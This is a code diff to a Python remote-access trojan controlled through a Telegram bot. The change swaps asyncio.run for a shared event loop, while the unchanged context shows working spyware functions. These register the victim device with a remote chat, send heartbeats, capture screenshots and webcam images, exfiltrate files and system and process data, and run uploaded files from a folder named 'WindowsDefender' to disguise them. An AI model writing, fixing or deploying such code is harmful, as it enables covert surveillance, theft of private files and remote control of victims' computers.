@@ -4,6 +4,10 @@ from datetime import datetime
 from pathlib import Path
 from telegram import Bot
 
+# Create event loop for async operations
+loop = asyncio.new_event_loop()
+asyncio.set_event_loop(loop)
+
 if sys.platform == 'win32':
     try:
         import ctypes
@@ -32,7 +36,7 @@ def register_device():
         if not bot: init_bot()
         # Format: #DEVICE_REGISTER|device_id|hostname|os|timestamp
         message = f"#DEVICE_REGISTER|{DEVICE_ID}|{platform.node()}|{platform.system()} {platform.release()}|{datetime.now().isoformat()}"
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
         print(f"✓ Device registered: {DEVICE_ID}")
     except Exception as e:
         print(f"✗ Registration failed: {e}")
@@ -47,7 +51,7 @@ def update_last_seen():
         if not bot: init_bot()
         # Format: #DEVICE_HEARTBEAT|device_id|timestamp
         message = f"#DEVICE_HEARTBEAT|{DEVICE_ID}|{datetime.now().isoformat()}"
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
         print(f"✓ Heartbeat sent")
     except Exception as e:
         print(f"✗ Heartbeat failed: {e}")
@@ -63,7 +67,7 @@ def execute_screenshot():
         with mss.mss() as sct: sct.shot(output=str(screenshot_path))
 
         with open(screenshot_path, 'rb') as photo:
-            asyncio.run(bot.send_photo(chat_id=CHAT_ID, photo=photo, caption=f"Screenshot from {DEVICE_ID}"))
+            loop.run_until_complete(bot.send_photo(chat_id=CHAT_ID, photo=photo, caption=f"Screenshot from {DEVICE_ID}"))
 
         screenshot_path.unlink()
         return True
@@ -86,7 +90,7 @@ def execute_webcam():
         if ret:
             cv2.imwrite(str(webcam_path), frame)
             with open(webcam_path, 'rb') as photo:
-                asyncio.run(bot.send_photo(chat_id=CHAT_ID, photo=photo, caption=f"Webcam from {DEVICE_ID}"))
+                loop.run_until_complete(bot.send_photo(chat_id=CHAT_ID, photo=photo, caption=f"Webcam from {DEVICE_ID}"))
             webcam_path.unlink()
             return True
         return False
@@ -103,7 +107,7 @@ def execute_sysinfo():
         info += f"CPU: {psutil.cpu_percent()}%\n"
         info += f"RAM: {psutil.virtual_memory().percent}%\n"
 
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=info))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=info))
         return True
     except Exception as e:
         print(f"Sysinfo error: {e}")
@@ -115,7 +119,7 @@ def execute_processes():
         procs = [f"PID {p.info['pid']}: {p.info['name'][:30]}" for p in psutil.process_iter(['pid', 'name']) if p.info][:20]
         text = f"≡ Processes - {DEVICE_ID}\n\n" + "\n".join(procs)
 
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=text))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=text))
         return True
     except Exception as e:
         print(f"Processes error: {e}")
@@ -139,20 +143,20 @@ def execute_sendfile(data):
         path = Path(filepath)
 
         if not path.exists():
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✕ File not found: {filepath}"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✕ File not found: {filepath}"))
             return False
 
         if path.stat().st_size > 50*1024*1024:
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✕ File too large: {filepath}"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✕ File too large: {filepath}"))
             return False
 
         with open(path, 'rb') as f:
-            asyncio.run(bot.send_document(chat_id=CHAT_ID, document=f, filename=path.name))
+            loop.run_until_complete(bot.send_document(chat_id=CHAT_ID, document=f, filename=path.name))
 
         return True
     except Exception as e:
         print(f"Sendfile error: {e}")
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✕ Error: {e}"))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✕ Error: {e}"))
         return False
 
 def execute_upload(data):
@@ -176,11 +180,11 @@ def execute_upload(data):
         import shutil
         shutil.move(str(source_file), str(target_file))
 
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✓ File uploaded: {target_file}"))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✓ File uploaded: {target_file}"))
         return True
     except Exception as e:
         print(f"Upload error: {e}")
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✕ Upload error: {e}"))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✕ Upload error: {e}"))
         return False
 
 def execute_list_files():
@@ -189,12 +193,12 @@ def execute_list_files():
         target_dir = Path("C:/Program Files/WindowsDefender")
 
         if not target_dir.exists():
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="✕ No uploaded files found"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="✕ No uploaded files found"))
             return False
 
         files = list(target_dir.glob("*"))
         if not files:
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="✕ No files in folder"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="✕ No files in folder"))
             return False
 
         # Create buttons for each file
@@ -206,7 +210,7 @@ def execute_list_files():
 
         keyboard.append([InlineKeyboardButton("← Back", callback_data='back')])
 
-        asyncio.run(bot.send_message(
+        loop.run_until_complete(bot.send_message(
             chat_id=CHAT_ID,
             text=f"▶ Uploaded Files ({len(files)}):\n\nSelect file to run:",
             reply_markup=InlineKeyboardMarkup(keyboard)
@@ -214,7 +218,7 @@ def execute_list_files():
         return True
     except Exception as e:
         print(f"List files error: {e}")
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✕ Error: {e}"))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✕ Error: {e}"))
         return False
 
 def execute_run_file(data):
@@ -225,16 +229,16 @@ def execute_run_file(data):
         file_path = target_dir / filename
 
         if not file_path.exists():
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✕ File not found: {filename}"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✕ File not found: {filename}"))
             return False
 
         # Run file
         subprocess.Popen(str(file_path), shell=True)
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✓ Running: {filename}"))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✓ Running: {filename}"))
         return True
     except Exception as e:
         print(f"Run file error: {e}")
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✕ Error running file: {e}"))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✕ Error running file: {e}"))
         return False
 
 def execute_dj_effect(data):
@@ -243,7 +247,7 @@ def execute_dj_effect(data):
         effect = data.get("effect", "")
 
         if sys.platform != 'win32':
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="✕ DJ effects only work on Windows"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="✕ DJ effects only work on Windows"))
             return False
 
         from ctypes import cast, POINTER
@@ -259,36 +263,36 @@ def execute_dj_effect(data):
             # Mute + set volume to 0
             volume.SetMute(1, None)
             volume.SetMasterVolumeLevelScalar(0.0, None)
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="🔴 ALL DISABLED: Muted + Volume 0%"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="🔴 ALL DISABLED: Muted + Volume 0%"))
 
         elif effect == 'enableall':
             # Unmute + set volume to 50%
             volume.SetMute(0, None)
             volume.SetMasterVolumeLevelScalar(0.5, None)
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="🟢 ALL ENABLED: Unmuted + Volume 50%"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="🟢 ALL ENABLED: Unmuted + Volume 50%"))
 
         elif effect == 'volup':
             current = volume.GetMasterVolumeLevelScalar()
             volume.SetMasterVolumeLevelScalar(min(current + 0.1, 1.0), None)
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="🔊 Volume increased"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="🔊 Volume increased"))
 
         elif effect == 'voldown':
             current = volume.GetMasterVolumeLevelScalar()
             volume.SetMasterVolumeLevelScalar(max(current - 0.1, 0.0), None)
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="🔉 Volume decreased"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="🔉 Volume decreased"))
 
         elif effect == 'mute':
             volume.SetMute(1, None)
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="🔇 Muted"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="🔇 Muted"))
 
         elif effect == 'unmute':
             volume.SetMute(0, None)
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="🔊 Unmuted"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="🔊 Unmuted"))
 
         elif effect == 'setvolume':
             vol_level = data.get("volume", 50) / 100.0
             volume.SetMasterVolumeLevelScalar(vol_level, None)
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"🎚 Volume set to {data.get('volume')}%"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"🎚 Volume set to {data.get('volume')}%"))
 
         elif effect == 'playsound':
             import winsound
@@ -305,10 +309,10 @@ def execute_dj_effect(data):
             elif sound == 'system':
                 winsound.MessageBeep()
 
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"🎵 Played: {sound}"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"🎵 Played: {sound}"))
 
         elif effect == 'stopsound':
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text="⏸ Sound stopped"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text="⏸ Sound stopped"))
 
         elif effect == 'tts':
             import pyttsx3
@@ -316,12 +320,12 @@ def execute_dj_effect(data):
             engine = pyttsx3.init()
             engine.say(text)
             engine.runAndWait()
-            asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"🎹 Spoke: {text}"))
+            loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"🎹 Spoke: {text}"))
 
         return True
     except Exception as e:
         print(f"DJ effect error: {e}")
-        asyncio.run(bot.send_message(chat_id=CHAT_ID, text=f"✕ DJ effect error: {e}"))
+        loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=f"✕ DJ effect error: {e}"))
         return False
 
 def check_commands():
